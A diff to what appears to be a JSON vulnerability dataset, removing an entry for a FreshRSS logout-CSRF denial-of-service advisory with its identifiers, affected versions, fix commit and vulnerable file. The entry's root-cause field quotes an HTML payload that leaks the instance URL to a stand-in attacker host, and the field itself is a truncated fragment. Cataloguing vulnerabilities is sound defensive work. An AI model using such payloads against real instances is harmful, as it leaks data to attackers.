@@ -213,38 +213,6 @@
       ]
     },
     {
-      "cve_id": "CVE-2025-59949",
-      "ghsa_id": "GHSA-w7f5-8vf9-f966",
-      "published_at": "2025-12-18",
-      "title": "Logout CSRF leads to DoS via <track src>",
-      "severity": "medium",
-      "cwe_ids": [
-        "CWE-352"
-      ],
-      "yasa_category": "network_protocol_boundaries",
-      "vuln_group": "logic_auth",
-      "affected_range": "<=1.27.0",
-      "fixed_version": "1.27.1",
-      "fix_commits": [
-        "3f9b7b333102fed5803d06b2366250860a9314c5"
-      ],
-      "vulnerable_locations": [
-        {
-          "file_path": "constants.php",
-          "line_ranges": [
-            [
-              6,
-              12
-            ]
-          ]
-        }
-      ],
-      "root_cause": "Requires knowing full URL of instance. Can be leaked via `<img referrerpolicy=\"unsafe-url\" src=//attacker.com>` on older FreshRSS i.e. <1.27.0 Save as `feed.xml` and serve it on a webserver:",
-      "reference_urls": [
-        "https://github.com/FreshRSS/FreshRSS/security/advisories/GHSA-w7f5-8vf9-f966"
-      ]
-    },
-    {
       "cve_id": "CVE-2025-61586",
       "ghsa_id": "GHSA-w35p-p867-qr4f",
       "published_at": "2025-09-27",
